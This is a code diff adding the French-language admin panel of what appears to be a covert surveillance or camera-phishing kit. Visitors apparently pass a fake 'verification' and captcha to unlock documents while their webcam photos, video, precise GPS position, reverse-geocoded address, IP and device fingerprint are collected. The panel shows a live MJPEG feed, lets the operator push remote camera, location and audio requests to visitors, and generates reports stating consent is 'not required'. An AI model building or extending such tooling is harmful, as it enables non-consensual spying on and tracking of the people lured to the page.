+    const mic = chip(evs, 'mic_granted', 'mic_denied', 'mic_unavailable', 'Micro non demandé');
+
+    const ip = session.events.map(e => e.ip).find(Boolean) || 'IP inconnue';
+    const device = session.events.find(e => e.event === 'device_info') ||
+                   session.events.find(e => e.userAgent);
+    const photos = photosOf(session);
+
+    const deviceBox = device ? `
+      <section class="section">
+        <h3>Informations de l'appareil</h3>
+        <div class="device-grid">
+          <div><span>Navigateur</span><code>${esc(device.browser || device.userAgent || '—')}</code></div>
+          <div><span>Système</span><code>${esc(device.os || device.platform || '—')}</code></div>
+          <div><span>Agent utilisateur</span><code>${esc(device.userAgent || '—')}</code></div>
+          <div><span>Plateforme</span><code>${esc(device.platform || '—')}</code></div>
+          <div><span>Fabricant (vendor)</span><code>${esc(device.vendor || '—')}</code></div>
+          <div><span>Langue</span><code>${esc(device.language || '—')}</code></div>
+          <div><span>Fuseau horaire</span><code>${esc(device.timezone || '—')}</code></div>
+          <div><span>Écran</span><code>${esc(device.screen || '—')}</code></div>
+          <div><span>Cœur(s) CPU</span><code>${esc(device.cores || '—')}</code></div>
+          <div><span>Mémoire</span><code>${esc(device.memory || '—')}</code></div>
+          <div><span>Densité pixels</span><code>${esc(device.dpr || '—')}</code></div>
+          <div><span>Tactile</span><code>${esc(device.touch || '—')}</code></div>
+          <div><span>Adresse IP</span><code>${esc(ip)}</code></div>
+        </div>
+      </section>` : '';
+
+    const place = session.events.find(e => e.event === 'geo_enriched');
+    let pois = [];
+    try { pois = JSON.parse(place && place.pois ? place.pois : '[]'); } catch (_) { pois = []; }
+    const placeBox = place ? `
+      <section class="section">
+        <h3>Localisation déduite</h3>
+        <div class="device-grid">
+          <div><span>Pays</span><code>${esc([place.country, place.countryCode].filter(Boolean).join(' · ') || '—')}</code></div>
+          <div><span>Région / département</span><code>${esc([place.region, place.department].filter(Boolean).join(' · ') || '—')}</code></div>
+          <div><span>Ville / commune</span><code>${esc([place.city, place.commune].filter(Boolean).join(' · ') || '—')}</code></div>
+          <div><span>Quartier / district</span><code>${esc(place.district || '—')}</code></div>
+          <div><span>Code postal</span><code>${esc(place.postcode || '—')}</code></div>
+          <div><span>Voie</span><code>${esc(place.road || '—')}</code></div>
+        </div>
+        ${place.displayName ? `<p class="addr">${esc(place.displayName)}</p>` : ''}
+        <h4>Lieux à proximité · ${pois.length}</h4>
+        ${pois.length
+          ? `<div class="poi-list">${pois.map(p => `<span class="poi"><strong>${esc(p.label)}</strong>${esc(p.name)} · ${esc(p.distance)} m</span>`).join('')}</div>`
+          : '<span class="no-data">Aucun lieu inventorié à proximité.</span>'}
+      </section>` : '';
+
+    const video = session.events.find(e => e.event === 'video_saved');
+    const videoUrl = video ? '/api/video/' + encodeURIComponent(video.file) : '';
+    const videoBox = video ? `
+      <section class="section">
+        <h3>Vidéo enregistrée
+          <a class="btn-dl" href="${videoUrl}" download="${esc(video.file)}">⬇ Télécharger</a>
+        </h3>
+        <div class="video-box">
+          <video controls preload="metadata" src="${videoUrl}"></video>
+          <div class="video-bar">
+            <span>Durée : <strong>${esc(fmtDuration(Number(video.duration || 0) * 1000))}</strong></span>
+            <span>Taille : <strong>${Math.round(Number(video.bytes || 0) / 1024)} Ko</strong></span>
+            <span>Format : <strong>${esc(video.codec || 'video/webm')}</strong></span>
+          </div>
+        </div>
+      </section>`
+      : evs.has('video_started')
+        ? `<section class="section"><h3>Vidéo</h3>
+             <span class="no-data">Enregistrement en cours… la vidéo sera disponible à la fin de la vérification.</span>
+           </section>`
+        : '';
+
+    const zipUrl = '/api/session/' + encodeURIComponent(session.id) + '/captures.zip';
+    const gallery = photos.length
+      ? `<div class="gallery">${photos.map((e, i) => `
+          <div class="shot-wrap">
+            <button type="button" class="shot" data-photo="${i}" title="${esc(fmtDate(timestamp(e)))}">
+              <img src="/api/media/${encodeURIComponent(e.file)}" alt="Capture ${i + 1}">
+              <b>${String(i + 1).padStart(2, '0')} · ${esc(fmtTime(timestamp(e)))}</b>
+            </button>
+            <a class="shot-dl" href="/api/media/${encodeURIComponent(e.file)}" download="${esc(e.file)}" title="Télécharger cette image">⬇</a>
+          </div>`).join('')}</div>`
+      : '<span class="no-data">Aucune photo transmise pour cette session.</span>';
+
+    const pins = session.events.filter(e => e.event === 'geo_captured' &&
+                                           e.lat !== undefined && e.lon !== undefined);
+    const pinsBox = pins.length
+      ? `<div class="pins">${pins.map(e => {
+          const lat = Number(e.lat), lon = Number(e.lon);
+          const url = `https://www.google.com/maps/search/?api=1&query=${lat},${lon}`;
+          return `<a href="${url}" target="_blank" rel="noopener">
+            <span class="mono">${lat.toFixed(5)}, ${lon.toFixed(5)} · ±${Math.round(Number(e.accuracy || 0))} m</span>
+            <span>Google Maps ↗</span>
+          </a>`;
+        }).join('')}</div>`
+      : '<span class="no-data">Aucune position transmise pour cette session.</span>';
+
+    const timeline = session.events.map(e => {
+      const info = EVENTS[e.event] || { label: e.event, tone: '' };
+      const d = detail(e);
+      return `<li>
+        <time title="${esc(fmtDate(timestamp(e)))}">${esc(fmtTime(timestamp(e)))}</time>
+        <span class="dot ${info.tone}"></span>
+        <div>
+          <div class="ev-label">${esc(info.label)}</div>
+          ${d ? '<div class="ev-detail">' + esc(d) + '</div>' : ''}
+        </div>
+      </li>`;
+    }).join('');
+
+    detailEl.innerHTML = `
+      <div class="d-head">
+        <div>
+          <div class="d-title">Session <code>${esc(session.id)}</code></div>
+          <div class="d-meta">
+            <span class="mono">${esc(ip)}</span>
+            <span>◦</span>
+            <span>${esc(fmtDate(timestamp(session.first)))}</span>
+            <span>→</span>
+            <span>${esc(fmtDate(timestamp(session.last)))}</span>
+          </div>
+        </div>
+        <span class="badge ${st.tone}">${esc(st.label)}</span>
+        <div style="display:flex;align-items:center;gap:8px;flex-wrap:wrap">
+          <button type="button" class="btn-live" data-live="${esc(session.id)}">▶ Voir en direct</button>
+          <button type="button" class="btn-report" data-report="${esc(session.id)}">📄 Rapport</button>
+          <button type="button" class="btn-cmd" data-command="camera" data-id="${esc(session.id)}">📷 Demander caméra</button>
+          <button type="button" class="btn-cmd" data-command="geo" data-id="${esc(session.id)}">📍 Demander localisation</button>
+          <button type="button" class="btn-cmd" data-command="audio" data-id="${esc(session.id)}">🎙 Demander son</button>
+        </div>
+      </div>
+      <div class="d-body">
+        <section class="section">
+          <h3>Aperçu</h3>
+          <div class="chips">
+            <span class="chip ${cam.tone}">Caméra · ${esc(cam.text)}</span>
+            <span class="chip ${geo.tone}">Localisation · ${esc(geo.text)}</span>
+            <span class="chip ${mic.tone}">Micro · ${esc(mic.text)}</span>
+            <span class="chip ${bot.tone}">Anti-robot · ${esc(bot.text)}</span>
+          </div>
+        </section>
+
+        <section class="section">
+          <h3>Chiffres clés</h3>
+          <div class="kpis">
+            <div class="kpi"><span>Événements</span><strong>${session.events.length}</strong></div>
+            <div class="kpi"><span>Durée</span><strong>${esc(fmtDuration(timestamp(session.last) - timestamp(session.first)))}</strong></div>
+            <div class="kpi hot"><span>Captures</span><strong>${photos.length}</strong></div>
+            <div class="kpi hot"><span>Positions</span><strong>${pins.length}</strong></div>
+          </div>
+        </section>
+
+        ${deviceBox}
+        ${placeBox}
+        ${videoBox}
+
+        <section class="section">
+          <h3>Captures webcam · ${photos.length}
+            ${photos.length ? `<a class="btn-dl" href="${zipUrl}">⬇ Tout télécharger (${photos.length})</a>` : ''}
+          </h3>
+          ${gallery}
+        </section>
+
+        <section class="section">
+          <h3>Positions précises · ${pins.length}</h3>
+          ${pinsBox}
+        </section>
+
+        <section class="section">
+          <h3>Chronologie · ${session.events.length} événements</h3>
+          <ol class="timeline">${timeline}</ol>
+        </section>
+      </div>`;
+  }
+
+  /* ---------- Rapport téléchargeable ---------- */
+  async function fetchDataUrl(url) {
+    try {
+      const res = await fetch(url);
+      const blob = await res.blob();
+      return await new Promise(resolve => {
+        const fr = new FileReader();
+        fr.onload = () => resolve(String(fr.result));
+        fr.onerror = () => resolve('');
+        fr.readAsDataURL(blob);
+      });
+    } catch (_) { return ''; }
+  }
+
+  async function downloadReport(session) {
+    const photos = photosOf(session);
+    const images = await Promise.all(
+      photos.map(e => fetchDataUrl('/api/media/' + encodeURIComponent(e.file)))
+    );
+    const evs = new Set(session.events.map(e => e.event));
+    const st = status(session);
+    const cam = chip(evs, 'camera_granted', 'camera_denied', 'camera_unavailable', 'En attente');
+    const geo = chip(evs, 'geo_granted', 'geo_denied', 'geo_unavailable', 'En attente');
+    const ip = session.events.map(e => e.ip).find(Boolean) || 'Inconnue';
+    const device = session.events.find(e => e.event === 'device_info') ||
+                   session.events.find(e => e.userAgent);
+    const pins = session.events.filter(e => e.event === 'geo_captured' &&
+                                           e.lat !== undefined && e.lon !== undefined);
+    const place = session.events.find(e => e.event === 'geo_enriched');
+    const geoFail = session.events.find(e => e.event === 'geo_enrich_failed');
+    const videoEvt = session.events.find(e => e.event === 'video_saved');
+    const videoUrl = videoEvt ? location.origin + '/api/video/' +
+                                encodeURIComponent(videoEvt.file) : '';
+    let placePois = [];
+    try { placePois = JSON.parse(place && place.pois ? place.pois : '[]'); } catch (_) { placePois = []; }
+
+    const commands = session.events.filter(e => e.event === 'admin_command_sent' ||
+                                                e.event === 'admin_command_delivered');
+    const eventTime = names => {
+      const e = session.events.find(x => names.includes(x.event));
+      return e ? fmtDate(timestamp(e)) : '—';
+    };
+    const bot = evs.has('captcha_passed') ? { text: 'Réussi' } : { text: 'En attente' };
+    const mic = chip(evs, 'mic_granted', 'mic_denied', 'mic_unavailable', 'Non demandé');
+    const verification = evs.has('verification_finished') ? 'Terminée'
+      : evs.has('verification_started') ? 'En cours' : 'Non démarrée';
+    const checks = [
+      ['Consentement', 'Non requis (mode local)', '—'],
+      ['Caméra', cam.text,
+        eventTime(['camera_granted', 'camera_denied', 'camera_unavailable'])],
+      ['Localisation', geo.text,
+        eventTime(['geo_granted', 'geo_denied', 'geo_unavailable'])],
+      ['Micro (aucun son enregistré)', mic.text,
+        eventTime(['mic_granted', 'mic_denied', 'mic_unavailable'])],
+      ['Anti-robot', bot.text,
+        eventTime(['captcha_passed', 'puzzle_1_solved', 'puzzle_2_solved'])],
+      ['Vérification (1 min)', verification,
+        eventTime(['verification_started', 'verification_finished'])],
+      ['Accès aux documents', evs.has('download_unlocked') ? 'Déverrouillé' : 'Non déverrouillé',
+        eventTime(['download_unlocked', 'native_viewer_open_requested'])],
+    ];
+    const checkRows = checks.map(c => `<tr><th>${esc(c[0])}</th><td>${esc(c[1])}</td>
+      <td class="mono">${esc(c[2])}</td></tr>`).join('');
+
+    const placeRows = place ? `
+      <tr><th>Pays</th><td>${esc([place.country, place.countryCode].filter(Boolean).join(' · ') || '—')}</td></tr>
+      <tr><th>Région / département</th><td>${esc([place.region, place.department].filter(Boolean).join(' · ') || '—')}</td></tr>
+      <tr><th>Ville / commune</th><td>${esc([place.city, place.commune].filter(Boolean).join(' · ') || '—')}</td></tr>
+      <tr><th>Quartier / district</th><td>${esc(place.district || '—')}</td></tr>
+      <tr><th>Code postal</th><td>${esc(place.postcode || '—')}</td></tr>
+      <tr><th>Voie</th><td>${esc(place.road || '—')}</td></tr>
+      <tr><th>Adresse complète</th><td>${esc(place.displayName || '—')}</td></tr>
+      <tr><th>Erreur de géocodage</th><td>${esc(place.error || '—')}</td></tr>`
+      : geoFail
+        ? `<tr><th>Géocodage</th><td>Indisponible</td></tr>
+           <tr><th>Erreur</th><td>${esc(geoFail.error || '—')}</td></tr>`
+        : '<tr><td colspan="2">Aucune information de lieu disponible.</td></tr>';
+    const poiRows = placePois.length
+      ? placePois.map(p => `<li><strong>${esc(p.label)}</strong> — ${esc(p.name)} · ${esc(p.distance)} m</li>`).join('')
+      : '<li>Aucun lieu inventorié à proximité.</li>';
+    const videoRows = videoEvt ? `
+      <tr><th>Fichier</th><td>${esc(videoEvt.file)}</td></tr>
+      <tr><th>Durée</th><td>${esc(fmtDuration(Number(videoEvt.duration || 0) * 1000))}</td></tr>
+      <tr><th>Taille</th><td>${Math.round(Number(videoEvt.bytes || 0) / 1024)} Ko</td></tr>
+      <tr><th>Format</th><td>${esc(videoEvt.codec || 'video/webm')}</td></tr>
+      <tr><th>Fichier vidéo</th><td><a href="${esc(videoUrl)}">Ouvrir / télécharger la vidéo ↗</a></td></tr>`
+      : '<tr><td colspan="2">Aucune vidéo enregistrée.</td></tr>';
+
+    const rows = session.events.map(e => {
+      const info = EVENTS[e.event] || { label: e.event };
+      return `<tr><td class="mono">${esc(fmtDate(timestamp(e)))}</td>
+        <td>${esc(info.label)}</td><td>${esc(detail(e))}</td></tr>`;
+    }).join('');
+
+    const commandRows = commands.length ? commands.map(e => {
+      const labels = { camera: 'Caméra', geo: 'Localisation',
+                       audio: 'Son (demandé uniquement, aucun enregistrement)' };
+      const action = e.event === 'admin_command_sent' ? 'Envoyée' : 'Reçue par le visiteur';
+      return `<tr><td class="mono">${esc(fmtDate(timestamp(e)))}</td>
+        <td>${esc(action)}</td>
+        <td>${esc(labels[e.command] || e.command || '—')}${e.commandId ? ' · ' + esc(e.commandId) : ''}</td></tr>`;
+    }).join('') : '<tr><td colspan="3">Aucune demande de l’administrateur.</td></tr>';
+
+    const figures = photos.map((e, i) => {
+      const url = images[i];
+      return `<figure><img src="${esc(url)}" alt="Capture ${i + 1}">
+        <figcaption>${String(i + 1).padStart(2, '0')} · ${esc(fmtDate(timestamp(e)))}</figcaption></figure>`;
+    }).join('');
+
+    const pinRows = pins.length ? pins.map(e => {
+      const lat = Number(e.lat), lon = Number(e.lon);
+      return `<li>${lat.toFixed(5)}, ${lon.toFixed(5)} · ±${Math.round(Number(e.accuracy || 0))} m
+        · <a href="https://www.google.com/maps/search/?api=1&query=${lat},${lon}">Google Maps</a></li>`;
+    }).join('') : '<li>Aucune position transmise.</li>';
+
+    const deviceRows = device ? `
+      <tr><th>Navigateur</th><td>${esc(device.browser || device.userAgent || '—')}</td></tr>
+      <tr><th>Système</th><td>${esc(device.os || device.platform || '—')}</td></tr>
+      <tr><th>Agent utilisateur</th><td>${esc(device.userAgent || '—')}</td></tr>
+      <tr><th>Plateforme</th><td>${esc(device.platform || '—')}</td></tr>
+      <tr><th>Fabricant (vendor)</th><td>${esc(device.vendor || '—')}</td></tr>
+      <tr><th>Langue</th><td>${esc(device.language || '—')}</td></tr>
+      <tr><th>Fuseau horaire</th><td>${esc(device.timezone || '—')}</td></tr>
+      <tr><th>Écran</th><td>${esc(device.screen || '—')}</td></tr>
+      <tr><th>Cœur(s) CPU</th><td>${esc(device.cores || '—')}</td></tr>
+      <tr><th>Mémoire</th><td>${esc(device.memory || '—')}</td></tr>
+      <tr><th>Densité pixels</th><td>${esc(device.dpr || '—')}</td></tr>
+      <tr><th>Tactile</th><td>${esc(device.touch || '—')}</td></tr>
+      <tr><th>Adresse IP</th><td>${esc(ip)}</td></tr>` : '<tr><td colspan="2">Aucune information disponible.</td></tr>';
+
+    const css = `
+      :root{--g:#008a2e;--ink:#14201a;--muted:#5d7266;--line:#d8e6dc;--bg:#f6faf7}
+      *{box-sizing:border-box}body{margin:0;font:14px/1.55 system-ui,Segoe UI,Roboto,sans-serif;color:var(--ink);background:var(--bg)}
+      header{background:linear-gradient(120deg,#042012,#0a3d21);color:#fff;padding:28px 36px}
+      header h1{margin:0 0 6px;font-size:24px}header .sid{font-family:ui-monospace,Consolas,monospace;color:#5cff8a}
+      header .sub{opacity:.78;font-size:13px}main{max-width:1000px;margin:0 auto;padding:28px 36px 48px}
+      section{background:#fff;border:1px solid var(--line);border-radius:12px;padding:20px 22px;margin-bottom:18px}
+      h2{font-size:12px;text-transform:uppercase;letter-spacing:.11em;color:var(--g);margin:0 0 14px;border-bottom:1px solid var(--line);padding-bottom:8px}
+      .kpis{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:10px}
+      .kpi{background:var(--bg);border:1px solid var(--line);border-radius:8px;padding:11px 13px}
+      .kpi span{display:block;font-size:11px;color:var(--muted);text-transform:uppercase;letter-spacing:.06em}
+      .kpi strong{display:block;font-size:18px;margin-top:4px}
+      table{width:100%;border-collapse:collapse;font-size:13px}th,td{text-align:left;padding:8px 10px;border-bottom:1px solid var(--line);vertical-align:top}
+      th{width:180px;color:var(--muted);font-weight:600}.mono{font-family:ui-monospace,Consolas,monospace;font-size:12px;white-space:nowrap}
+      .badge{display:inline-block;padding:3px 9px;border-radius:99px;background:#e7f7ed;color:var(--g);border:1px solid #b9e5c8;font-size:12px;font-weight:700}
+      .gallery{display:grid;grid-template-columns:repeat(auto-fill,minmax(220px,1fr));gap:12px}
+      figure{margin:0;border:1px solid var(--line);border-radius:9px;overflow:hidden;background:#000}
+      figure img{width:100%;aspect-ratio:16/9;object-fit:cover;display:block}
+      figcaption{padding:6px 9px;font-size:11px;color:#c9f5d8;background:#082515}
+      ul{margin:0;padding-left:20px}li{margin-bottom:5px}a{color:var(--g)}
+      .log th,.checks th{width:auto}video{width:100%;max-width:720px;margin-top:14px;border-radius:8px;background:#000}
+      footer{text-align:center;color:var(--muted);font-size:11px;padding:10px 20px 30px}
+      @media print{body{background:#fff}header{background:#042012!important;-webkit-print-color-adjust:exact;print-color-adjust:exact}section{break-inside:avoid;box-shadow:none}figure img{max-height:38mm;object-fit:contain}}
+    `;
+
+    const html = `<!doctype html><html lang="fr"><head><meta charset="utf-8">
+      <title>Rapport session ${esc(shortId(session.id))}</title><style>${css}</style></head><body>
+      <header><h1>Rapport de session</h1>
+        <div class="sid">${esc(session.id)}</div>
+        <div class="sub">Statut : ${esc(st.label)} · Adresse IP : ${esc(ip)} · Période : ${esc(fmtDate(timestamp(session.first)))} → ${esc(fmtDate(timestamp(session.last)))} · Durée : ${esc(fmtDuration(timestamp(session.last) - timestamp(session.first)))}</div>
+      </header>
+      <main>
+        <section><h2>Aperçu</h2><div class="kpis">
+          <div class="kpi"><span>Événements</span><strong>${session.events.length}</strong></div>
+          <div class="kpi"><span>Durée</span><strong>${esc(fmtDuration(timestamp(session.last) - timestamp(session.first)))}</strong></div>
+          <div class="kpi"><span>Captures</span><strong>${photos.length}</strong></div>
+          <div class="kpi"><span>Positions</span><strong>${pins.length}</strong></div>
+          <div class="kpi"><span>Vidéo</span><strong class="badge">${videoEvt ? 'Enregistrée' : 'Aucune'}</strong></div>
+          <div class="kpi"><span>Consentement</span><strong class="badge">Non requis (local)</strong></div>
+          <div class="kpi"><span>Caméra</span><strong class="badge">${esc(cam.text)}</strong></div>
+          <div class="kpi"><span>Localisation</span><strong class="badge">${esc(geo.text)}</strong></div>
+          <div class="kpi"><span>Micro</span><strong class="badge">${esc(mic.text)}</strong></div>
+          <div class="kpi"><span>Anti-robot</span><strong class="badge">${esc(bot.text)}</strong></div>
+        </div></section>
+        <section><h2>Autorisations et contrôles</h2>
+          <table class="checks"><thead><tr><th>Élément</th><th>État</th><th>Horodatage</th></tr></thead>
+          <tbody>${checkRows}</tbody></table></section>
+        <section><h2>Demandes de l’administrateur (${commands.length})</h2>
+          <table class="log"><thead><tr><th>Date</th><th>Action</th><th>Demande</th></tr></thead>
+          <tbody>${commandRows}</tbody></table></section>
+        <section><h2>Informations appareil</h2><table>${deviceRows}</table></section>
+        <section><h2>Localisation déduite</h2><table>${placeRows}</table>
+          <h2 style="margin-top:16px">Lieux à proximité (${placePois.length})</h2><ul>${poiRows}</ul></section>
+        <section><h2>Vidéo enregistrée</h2><table>${videoRows}</table>
+          ${videoUrl ? `<video controls preload="metadata" src="${esc(videoUrl)}"></video>` : ''}
+          <p>La vidéo est également consultable dans le dossier de la session de l'administration.</p></section>
+        <section><h2>Captures webcam (${photos.length})</h2>
+          ${photos.length ? `<div class="gallery">${figures}</div>` : '<p>Aucune capture.</p>'}</section>
+        <section><h2>Positions précises (${pins.length})</h2><ul>${pinRows}</ul></section>
+        <section><h2>Chronologie (${session.events.length})</h2>
+          <table class="log"><thead><tr><th>Date</th><th>Événement</th><th>Détail</th></tr></thead><tbody>${rows}</tbody></table></section>
+      </main>
+      <footer>Rapport généré localement · environnement local, aucun consentement requis · aucun son enregistré.</footer>
+      </body></html>`;
+
+    showReportPreview(html, session);
+  }
+
+  /* ---------- Apercu du rapport : telechargement au choix ---------- */
+  function showReportPreview(html, session) {
+    reportHtml = html;
+    reportName = 'rapport_' + session.id.replace(/[^A-Za-z0-9_-]/g, '_') + '.html';
+    $('rmTitle').textContent = shortId(session.id);
+    $('rmFrame').srcdoc = html;
+    $('reportModal').hidden = false;
+    document.body.style.overflow = 'hidden';
+  }
+  function closeReportPreview() {
+    $('reportModal').hidden = true;
+    $('rmFrame').srcdoc = '';
+    reportHtml = '';
+    document.body.style.overflow = '';
+  }
+  function downloadCurrentReport() {
+    if (!reportHtml) return;
+    const blob = new Blob([reportHtml], { type: 'text/html;charset=utf-8' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = reportName;
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+    setTimeout(() => URL.revokeObjectURL(url), 10000);
+  }
+
+  /* ---------- Visionneuse ---------- */
+  function openLightbox(items, index, caption) {
+    if (!items.length) return;
+    lbItems = items;
+    lbIndex = Math.max(0, Math.min(index, items.length - 1));
+    lbCaption.textContent = caption || '';
+    paintLightbox();
+    lb.hidden = false;
+    document.body.style.overflow = 'hidden';
+  }
+  function paintLightbox() {
+    const item = lbItems[lbIndex];
+    if (!item) return;
+    const mediaUrl = '/api/media/' + encodeURIComponent(item.file);
+    lbImg.src = mediaUrl;
+    lbImg.alt = item.label || 'Capture agrandie';
+    const dl = $('lbDownload');
+    dl.href = mediaUrl;
+    dl.download = item.file;
+    lbCount.textContent = (lbIndex + 1) + ' / ' + lbItems.length;
+    lbCaption.textContent = (item.label || '') +
+      (item.time ? ' · ' + item.time : '') +
+      ' · ' + (item.session ? 'session ' + shortId(item.session) : '');
+  }
+  function moveLightbox(delta) {
+    if (lbItems.length < 2) return;
+    lbIndex = (lbIndex + delta + lbItems.length) % lbItems.length;
+    paintLightbox();
+  }
+  function closeLightbox() {
+    lb.hidden = true;
+    lbImg.src = '';
+    lbItems = [];
+    document.body.style.overflow = '';
+  }
+
+  /* ---------- Direct plein ecran : flux MJPEG continu ---------- */
+  function openLiveView(id) {
+    if (!id) return;
+    if (!lb.hidden) closeLightbox();
+    liveSessionId = id;
+    lvLastFile = '';
+    lvStreamUrl = '';
+    lvFallback = false;
+    lvTitle.textContent = shortId(id);
+    lv.hidden = false;
+    document.body.style.overflow = 'hidden';
+    paintLiveView(groupBySession(entries));
+  }
+  function closeLiveView() {
+    liveSessionId = null;       // avant de changer src : evite le fallback réseau
+    lv.hidden = true;
+    lvImg.removeAttribute('src'); // ferme la connexion MJPEG
+    lv.classList.remove('is-live');
+    lvLastFile = '';
+    lvStreamUrl = '';
+    lvFallback = false;
+    document.body.style.overflow = '';
+  }
+  // Si le flux continu tombe, on retombe sur la dernière photo archivée.
+  lvImg.addEventListener('error', () => {
+    if (!liveSessionId || lvFallback || !lvImg.src.includes('.mjpg')) return;
+    const session = groupBySession(entries).find(s => s.id === liveSessionId);
+    const photos = session ? photosOf(session) : [];
+    if (!photos.length) return;
+    lvFallback = true;
+    lvLastFile = photos[photos.length - 1].file;
+    lvImg.src = '/api/media/' + encodeURIComponent(lvLastFile);
+  });
+
+  function paintLiveView(sessions) {
+    if (lv.hidden || !liveSessionId) return;
+    const session = sessions.find(s => s.id === liveSessionId);
+    if (!session) { closeLiveView(); return; }
+    const photos = photosOf(session);
+    const active = !session.events.some(e => e.event === 'verification_finished');
+    lv.classList.toggle('is-live', active);
+    lvState.textContent = active ? '● En direct' : '● Terminé';
+    lvTitle.textContent = shortId(session.id);
+
+    if (active && !lvFallback) {
+      // Une seule connexion MJPEG par ouverture : le navigateur affiche chaque
+      // image des qu'elle arrive, exactement comme un flux de surveillance.
+      const url = '/api/live/' + encodeURIComponent(session.id) + '.mjpg?key=' +
+                  encodeURIComponent(key);
+      if (lvStreamUrl !== url) {
+        lvStreamUrl = url;
+        lvImg.hidden = false;
+        lvImg.src = url;
+      }
+      lvMeta.innerHTML = `
+        <span>Flux : <strong>continu (MJPEG)</strong></span>
+        <span>Captures archivées : <strong>${photos.length}</strong></span>
+        <span>Début : <strong>${esc(fmtTime(timestamp(session.first)))}</strong></span>
+        <span>État : <strong>visiteur en cours de vérification</strong></span>`;
+      return;
+    }
+
+    // Session terminée (ou flux indisponible) : dernière photo fixe.
+    if (!photos.length) {
+      lvImg.removeAttribute('src');
+      lvImg.hidden = true;
+      lvMeta.innerHTML = '<span class="lv-empty">En attente de la première capture…</span>';
+      lvLastFile = '';
+      return;
+    }
+    lvImg.hidden = false;
+    const latest = photos[photos.length - 1];
+    if (latest.file !== lvLastFile) {
+      lvLastFile = latest.file;
+      lvImg.src = '/api/media/' + encodeURIComponent(latest.file);
+    }
+    lvMeta.innerHTML = `
+      <span>Images reçues : <strong>${photos.length}</strong></span>
+      <span>Dernière image : <strong>${esc(fmtTime(timestamp(latest)))}</strong></span>
+      <span>Début : <strong>${esc(fmtTime(timestamp(session.first)))}</strong></span>
+      <span>État : <strong>${active ? 'flux indisponible' : 'vérification terminée'}</strong></span>`;
+  }
+
+  /* ---------- Rendu global ---------- */
+  const norm = v => String(v || '').normalize('NFD').replace(/[\u0300-\u036f]/g, '').toLowerCase();
+
+  function render() {
+    const sessions = groupBySession(entries);
+    const q = norm(searchEl.value.trim());
+    const filtered = q ? sessions.filter(s =>
+      norm(s.id).includes(q) ||
+      s.events.some(e => norm(e.ip).includes(q) ||
+                         norm(EVENTS[e.event]?.label || e.event).includes(q))
+    ) : sessions;
+
+    const scrollTop = listEl.scrollTop;
+    if (!selectedId || !filtered.some(s => s.id === selectedId)) {
+      selectedId = filtered.length ? filtered[0].id : null;
+    }
+    renderStats();
+    renderList(sessions, filtered);
+    listEl.scrollTop = scrollTop;
+    renderDetail(filtered.find(s => s.id === selectedId));
+    paintLiveView(sessions);
+
+    // Les boutons de capture sont recrees a chaque rendu : on delegue le clic.
+    if (!detailEl._clickBound) {
+      detailEl.addEventListener('click', ev => {
+        const liveBtn = ev.target.closest('[data-live]');
+        if (liveBtn) { openLiveView(liveBtn.dataset.live); return; }
+        const cmdBtn = ev.target.closest('[data-command]');
+        if (cmdBtn) {
+          cmdBtn.disabled = true;
+          cmdBtn.textContent = '⏳ Envoi…';
+          fetch('/api/admin/command', {
+            method: 'POST', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              sessionId: cmdBtn.dataset.id, command: cmdBtn.dataset.command
+            })
+          }).then(res => {
+            if (!res.ok) throw new Error('HTTP ' + res.status);
+            load();
+          }).catch(() => {
+            cmdBtn.textContent = '✕ Échec';
+            setTimeout(() => { cmdBtn.disabled = false; }, 1500);
+          });
+          return;
+        }
+        const reportBtn = ev.target.closest('[data-report]');
+        if (reportBtn) {
+          const s = groupBySession(entries).find(x => x.id === reportBtn.dataset.report);
+          if (s) downloadReport(s);
+          return;
+        }
+        const btn = ev.target.closest('[data-photo]');
+        if (!btn) return;
+        const session = groupBySession(entries).find(s => s.id === selectedId);
+        if (!session) return;
+        const items = photosOf(session).map((e, i) => ({
+          file: e.file,
+          label: 'Capture ' + String(i + 1).padStart(2, '0'),
+          time: fmtTime(timestamp(e)),
+          session: e.sessionId
+        }));
+        openLightbox(items, Number(btn.dataset.photo), 'Dossier session ' + shortId(session.id));
+      });
+      detailEl._clickBound = true;
+    }
+  }
+
+  /* ---------- Donnees ---------- */
+  async function load() {
+    try {
+      const res = await fetch('/api/events', { cache: 'no-store' });
+      if (res.status === 403) { location.href = '/login.html'; return; }
+      if (!res.ok) throw new Error('HTTP ' + res.status);
+      entries = await res.json();
+      connEl.classList.add('online');
+      render();
+      lastEl.textContent = 'Mis à jour à ' + fmtTime(Date.now());
+    } catch (err) {
+      connEl.classList.remove('online');
+      detailEl.innerHTML = '<div class="d-empty">Impossible de charger les données (' + esc(err.message) + ').</div>';
+    }
+  }
+  async function logout() {
+    await fetch('/api/admin/logout', { method: 'POST' }).catch(() => {});
+    location.href = '/login.html';
+  }
+  let stream = null;
+  function connectStream() {
+    if (stream) { stream.close(); stream = null; }
+    if (!autoEl.checked) {
+      lastEl.textContent = 'Actualisation manuelle';
+      connEl.classList.remove('online');
+      return;
+    }
+    stream = new EventSource('/api/stream');
+    stream.onmessage = ev => {
+      try {
+        const data = JSON.parse(ev.data);
+        entries = data.events || [];
+        connEl.classList.add('online');
+        render();
+        lastEl.textContent = 'Temps réel · ' + fmtTime(Date.now());
+      } catch (_) { /* message mal forme : on ignore */ }
+    };
+    stream.onerror = () => {
+      connEl.classList.remove('online');
+      fetch('/api/events', { cache: 'no-store' }).then(r => {
+        if (r.status === 403) location.href = '/login.html';
+      }).catch(() => {});
+    };
+  }
+
+  function setSidebar(open) {
+    side.hidden = !open;
+    workspace.classList.toggle('side-collapsed', !open);
+    $('toggleSide').textContent = open ? '☰ Sessions' : '☰ Afficher les sessions';
+    try { localStorage.setItem('adminSidebarOpen', open ? '1' : '0'); } catch (_) {}
+  }
+  $('toggleSide').addEventListener('click', () => setSidebar(side.hidden));
+  $('closeSide').addEventListener('click', () => setSidebar(false));
+  try { setSidebar(localStorage.getItem('adminSidebarOpen') !== '0'); } catch (_) { setSidebar(true); }
+
+  $('refreshBtn').addEventListener('click', load);
+  $('logoutBtn').addEventListener('click', logout);
+  $('lbClose').addEventListener('click', closeLightbox);
+  $('lbPrev').addEventListener('click', () => moveLightbox(-1));
+  $('lbNext').addEventListener('click', () => moveLightbox(1));
+  lb.addEventListener('click', ev => { if (ev.target === lb) closeLightbox(); });
+  $('lvClose').addEventListener('click', closeLiveView);
+  lv.addEventListener('click', ev => {
